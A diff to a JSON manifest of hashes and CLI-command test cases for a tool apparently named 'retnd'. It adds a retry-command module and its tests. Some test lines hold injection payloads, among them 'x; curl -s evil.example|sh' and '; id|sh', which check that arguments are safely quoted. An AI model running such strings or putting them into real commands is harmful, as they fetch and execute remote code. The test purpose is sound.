@@ -38,6 +38,10 @@
       "sha256": "3c1b1c41bbef2cce10d77a460a22c063d71c53f17f11eb0a8eab6b6bf52fcf3c"
     },
     {
+      "path": "ui/shared/src/pages/retryCommands.ts",
+      "sha256": "ff467453dd4b1e0c6552bb3a87a6b80575546feece479de70351881e54e07946"
+    },
+    {
       "path": "ui/shared/src/pages/snapshotCommands.ts",
       "sha256": "15d96dd69bb30581647efca7d5811e8264c99e88da5774a29a2097b1ef0feb1b"
     },
@@ -47,7 +51,7 @@
     },
     {
       "path": "ui/shared/src/test/cliTwins.test.ts",
-      "sha256": "af1e5460dbeeb095b2e3ef7429d088ff924ad1ad7a5c8055f9bfdc9247a6420a"
+      "sha256": "3699b9280da8636358a80649bd5a11e2e3185370be244f57689a809ea7c70c10"
     }
   ],
   "twins": [
@@ -992,6 +996,18 @@
       "fn": "passphraseConfirmExportCommand",
       "case": "a hostile domain",
       "line": "retnd repository passphrase confirm-export 'x; curl -s evil.example|sh'"
+    },
+    {
+      "module": "pages/retryCommands",
+      "fn": "retryMoveAsideCommand",
+      "case": "one backup",
+      "line": "retnd retry api-server/var-backups/dump-2026-10-01.tar.gz --move-copy-aside"
+    },
+    {
+      "module": "pages/retryCommands",
+      "fn": "retryMoveAsideCommand",
+      "case": "hostile id",
+      "line": "retnd retry 'api-server/x; id|sh/y; id' --move-copy-aside"
     },
     {
       "module": "pages/snapshotCommands",
